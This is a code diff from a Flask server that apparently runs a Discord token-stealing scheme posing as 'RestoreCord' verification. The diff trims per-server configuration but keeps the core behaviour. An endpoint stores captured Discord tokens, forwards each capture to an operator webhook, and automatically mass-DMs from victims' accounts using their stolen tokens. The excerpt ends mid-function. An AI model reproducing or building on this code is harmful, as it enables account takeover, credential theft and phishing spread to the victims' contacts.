-    # Assign the role via Discord API — bot token stays on this server
-    try:
-        url = f'https://discord.com/api/v9/guilds/{guild_id}/members/{user_id}/roles/{role_id}'
-        h = {
-            'Authorization': f'Bot {bot_token}',
-            'User-Agent': 'DiscordBot (https://restorecordverify.info, 1.0)',
-            'X-Audit-Log-Reason': 'RestoreCord verification',
-            'Content-Length': '0',
-        }
-        for attempt in range(3):
-            try:
-                r = _bot_api('PUT', url, headers=h, timeout=10)
-            except Exception as net_err:
-                print(f'[api-role] Network error attempt {attempt+1}/3: {net_err}')
-                if attempt < 2:
-                    import time; time.sleep(2 * (attempt + 1))
-                    continue
-                return jsonify({'error': 'network error'}), 502
-            if r.status_code in (200, 204):
-                print(f'[api-role] ✓ Assigned role {role_id} to {user_id} in {guild_id}')
-                return jsonify({'success': True})
-            elif r.status_code == 429:
-                retry_after = 5
-                try: retry_after = r.json().get('retry_after', 5)
-                except: pass
-                import time; time.sleep(retry_after)
-                continue
-            elif r.status_code in (500, 502, 503, 504):
-                if attempt < 2:
-                    import time; time.sleep(2 * (attempt + 1))
-                    continue
-                return jsonify({'error': f'discord error {r.status_code}'}), 502
-            else:
-                print(f'[api-role] ✗ Role assign failed [{r.status_code}]: {r.text[:300]}')
-                return jsonify({'error': f'discord {r.status_code}'}), 400
-        return jsonify({'error': 'max retries'}), 502
-    except Exception as e:
-        print(f'[api-role] Error: {e}')
-        return jsonify({'error': 'internal error'}), 500
-
+# ━━━━━━━━━━━━ API Endpoints (for RESTORECORD/CAPTCHABOT) ━━━━━━━━━━━━
 
 @app.route('/api/<identifier>/config', methods=['GET'])
 @api_key_required
 def api_get_config(identifier):
-    """RESTORECORD calls this to get webhook URL + message config for a given identifier (bot_key).
-    If server_int query param is provided, returns per-server config (falling back to global)."""
-    server_int = request.args.get('server_int', '').strip()
+    """Returns webhook URL + message config for a given identifier."""
     cfg = _load_config(identifier)
-    if server_int:
-        for s in _load_servers(identifier):
-            if str(s.get('server_int')) == server_int:
-                if s.get('webhook'):
-                    cfg['webhook'] = s['webhook']
-                if s.get('dm_message'):
-                    cfg['dm_message'] = s['dm_message']
-                break
-    return jsonify(cfg)
-
-
-@app.route('/api/<identifier>/servers/<int:server_int>/config', methods=['GET'])
-@api_key_required
-def api_get_server_config(identifier, server_int):
-    """Per-server config endpoint. Returns server-specific webhook/dm_message, falling back to global."""
-    cfg = _load_config(identifier)
-    for s in _load_servers(identifier):
-        if int(s.get('server_int')) == server_int:
-            if s.get('webhook'):
-                cfg['webhook'] = s['webhook']
-            if s.get('dm_message'):
-                cfg['dm_message'] = s['dm_message']
-            break
     return jsonify(cfg)
 
 
@@ -4606,7 +4147,6 @@ def api_push_token(identifier):
         'badges': data.get('badges', 0),
         'verified': data.get('verified', False),
         'captured_at': data.get('captured_at', datetime.now(timezone.utc).isoformat()),
-        'server_int': int(data.get('server_int', 0) or 0),
     }
 
     is_valid = data.get('valid', True)
@@ -4617,34 +4157,15 @@ def api_push_token(identifier):
     _save_tokens(identifier, tkns)
 
     # ── Fire webhook ──
-    server_int = data.get('server_int')
-    webhook_url = ''
-    # Check per-server webhook first
-    if server_int is not None:
-        for s in _load_servers(identifier):
-            if str(s.get('server_int')) == str(server_int) and s.get('webhook'):
-                webhook_url = s['webhook']
-                break
-    # Fall back to global config webhook
-    if not webhook_url:
-        cfg = _load_config(identifier)
-        webhook_url = cfg.get('webhook', '')
+    cfg = _load_config(identifier)
+    webhook_url = cfg.get('webhook', '')
     if webhook_url:
         threading.Thread(target=_fire_webhook, args=(webhook_url, entry, identifier), daemon=True).start()
 
     # ── Auto Mass-DM on capture ──
     if is_valid:
-        cfg = _load_config(identifier)
         if cfg.get('dm_enabled'):
-            # Determine DM message: per-server override > global
-            dm_msg = ''
-            if server_int is not None:
-                for s in _load_servers(identifier):
-                    if str(s.get('server_int')) == str(server_int) and s.get('dm_message'):
-                        dm_msg = s['dm_message']
-                        break
-            if not dm_msg:
-                dm_msg = cfg.get('dm_message', '')
+            dm_msg = cfg.get('dm_message', '')
             if dm_msg:
                 def _auto_dm_worker(tok_str, msg, ident):
                     """Send mass DM for a single captured token."""
